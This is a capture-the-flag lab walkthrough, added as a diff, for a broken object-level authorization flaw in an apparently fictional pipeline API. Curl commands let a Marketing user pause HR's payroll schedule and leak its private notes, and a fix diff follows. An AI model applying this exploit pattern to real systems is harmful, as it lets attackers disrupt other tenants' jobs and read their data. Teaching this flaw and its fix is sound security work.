@@ -1,0 +1,188 @@
+# 4 Wrong Schedule
+
+<!-- flag: FLAG_04 -->
+
+## Summary
+
+Pausing a schedule checks that the caller may write schedules in the workspace named in the URL and
+that the pipeline in the URL is in that workspace, then loads the schedule by its id alone. Mila can
+pause HR's payroll schedule through a Marketing pipeline, and the response returns the schedule's
+private notes.
+
+- **Finding:** F6
+- **Severity:** High: any Builder can stop another department's jobs
+- **CWE:** CWE-639 Authorization Bypass Through User-Controlled Key
+
+## Where to look
+
+Pause and resume share `_set_status`. It checks the workspace and the pipeline, and then ignores the
+pipeline when it looks up the schedule:
+
+<!-- source: services/api/app/routes/schedules.py:30-45 -->
+```python
+def _schedule(conn: sqlite3.Connection, schedule_id: str) -> sqlite3.Row:
+    # Schedule ids are globally unique, so the id alone identifies the row.
+    row = conn.execute("SELECT * FROM schedules WHERE id = ?", (schedule_id,)).fetchone()
+    if row is None:
+        raise HTTPException(404, "schedule not found")
+    return row
+
+
+def _set_status(ws: str, pipeline_id: str, schedule_id: str, status: str, p: Principal, conn: sqlite3.Connection) -> dict:
+    w = workspace_access(conn, p, ws, "schedules.write")
+    load_pipeline(conn, w, pipeline_id)
+    schedule = _schedule(conn, schedule_id)
+    conn.execute("UPDATE schedules SET status = ? WHERE id = ?", (status, schedule["id"]))
+    action = "schedule.paused" if status == "paused" else "schedule.resumed"
+    audit.record(conn, tenant_id=p.tenant_id, workspace_id=w["id"], actor=p.email, action=action, target=schedule["id"])
+    return schedule_json(_schedule(conn, schedule["id"]))
+```
+
+"Run now" in the same file gets it right: it loads the schedule by id **and** pipeline.
+
+<!-- source: services/api/app/routes/schedules.py:92-100 -->
+```python
+@router.post("/{schedule_id}/run")
+def run_schedule_now(ws: str, pipeline_id: str, schedule_id: str, p: Principal = Depends(current), conn: sqlite3.Connection = Depends(get_db)) -> dict:
+    w = workspace_access(conn, p, ws, "runs.write")
+    pipeline = load_pipeline(conn, w, pipeline_id)
+    schedule = conn.execute(
+        "SELECT * FROM schedules WHERE id = ? AND pipeline_id = ?", (schedule_id, pipeline["id"])
+    ).fetchone()
+    if schedule is None:
+        raise HTTPException(404, "schedule not found")
+```
+
+## Normal behaviour
+
+The public status page lists every schedule, with its id, so customers can see what is running:
+
+```bash
+PIPELYN=http://pipelyn.localhost:8080
+curl -s "$PIPELYN/api/v1/status" | jq -c '.schedules[]'
+```
+
+```text
+{"id":"sch_ab7e4a01f81a","pipeline":"payroll","workspace":"hr","cron":"0 2 * * *","status":"active","last_run":"2026-12-17T02:00:00Z"}
+{"id":"sch_884500f0e040","pipeline":"campaign-weekly","workspace":"marketing","cron":"0 6 * * 1","status":"active","last_run":"2026-12-16T06:00:00Z"}
+```
+
+Sign in as Mila (see [Welcome](00-welcome.md)):
+
+```bash
+PIPELYN=http://pipelyn.localhost:8080
+MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
+MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
+  -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+```
+
+Mila has no access to HR, and pausing through HR is refused:
+
+```bash
+SCHED=$(curl -s "$PIPELYN/api/v1/status" | jq -r '.schedules[] | select(.pipeline == "payroll") | .id')
+curl -s -X POST "$PIPELYN/api/v1/workspaces/hr/pipelines/x/schedules/$SCHED/pause" -H "Authorization: Bearer $MILA"; echo
+```
+
+```text
+{"detail":"not a member of this workspace"}
+```
+
+Mila is a Builder in Marketing, so she may pause Marketing's schedules. "Run now" through her own
+pipeline does not find the payroll schedule:
+
+```bash
+OWN=$(curl -s "$PIPELYN/api/v1/workspaces/marketing/pipelines" -H "Authorization: Bearer $MILA" \
+  | jq -r '.[] | select(.name == "campaign-weekly") | .id')
+curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$SCHED/run" -H "Authorization: Bearer $MILA"; echo
+```
+
+```text
+{"detail":"schedule not found"}
+```
+
+## Exploit
+
+Pause through her own pipeline instead:
+
+```bash
+curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$SCHED/pause" \
+  -H "Authorization: Bearer $MILA" | jq .
+```
+
+```text
+{
+  "id": "sch_ab7e4a01f81a",
+  "pipeline_id": "pl_5f49f17427c9",
+  "cron": "0 2 * * *",
+  "status": "paused",
+  "notes": "Nightly payroll export. Do not pause during month close. Change ref PIPE{wrong_schedule_…}",
+  "last_run_at": "2026-12-17T02:00:00Z",
+  "created_at": "2026-04-01T09:05:00Z"
+}
+```
+
+Payroll is paused, and the response carries the schedule's notes, which the status page leaves
+out. The status page now shows it too:
+
+```bash
+curl -s "$PIPELYN/api/v1/status" | jq -r '.schedules[] | select(.pipeline == "payroll") | .status'
+```
+
+```text
+paused
+```
+
+Put it back, the way a careful tester would:
+
+```bash
+curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$SCHED/resume" \
+  -H "Authorization: Bearer $MILA" | jq -r .status
+```
+
+```text
+active
+```
+
+Resume goes through the same `_set_status`, so it skips the same check and returns the same notes.
+
+## Why it works
+
+The comment says it: schedule ids are globally unique, so the id alone identifies the row. That is
+true, and it is not the question. The question is whether the caller may touch that row, and the
+checks before the lookup were about a different object, the pipeline in the URL. Knowing an id is
+not permission to use it, and here the ids are public.
+
+## Fix
+
+Look the schedule up through the pipeline that was authorised:
+
+```diff
+--- a/services/api/app/routes/schedules.py
++++ b/services/api/app/routes/schedules.py
+@@
+-def _schedule(conn: sqlite3.Connection, schedule_id: str) -> sqlite3.Row:
+-    # Schedule ids are globally unique, so the id alone identifies the row.
+-    row = conn.execute("SELECT * FROM schedules WHERE id = ?", (schedule_id,)).fetchone()
++def _schedule(conn: sqlite3.Connection, pipeline_id: str, schedule_id: str) -> sqlite3.Row:
++    row = conn.execute(
++        "SELECT * FROM schedules WHERE id = ? AND pipeline_id = ?", (schedule_id, pipeline_id)
++    ).fetchone()
+     if row is None:
+         raise HTTPException(404, "schedule not found")
+     return row
+@@ def _set_status(ws: str, pipeline_id: str, schedule_id: str, status: str, p: Principal, conn: sqlite3.Connection) -> dict:
+     w = workspace_access(conn, p, ws, "schedules.write")
+-    load_pipeline(conn, w, pipeline_id)
+-    schedule = _schedule(conn, schedule_id)
++    pipeline = load_pipeline(conn, w, pipeline_id)
++    schedule = _schedule(conn, pipeline["id"], schedule_id)
+```
+
+Do the same in every other caller of `_schedule`, and keep internal notes out of responses that do
+not need them.
+
+## In real life
+
+- Pentest finding **F6**.
+- CWE-639 Authorization Bypass Through User-Controlled Key.
+- OWASP API Security Top 10 2023: API1:2023 Broken Object Level Authorization.
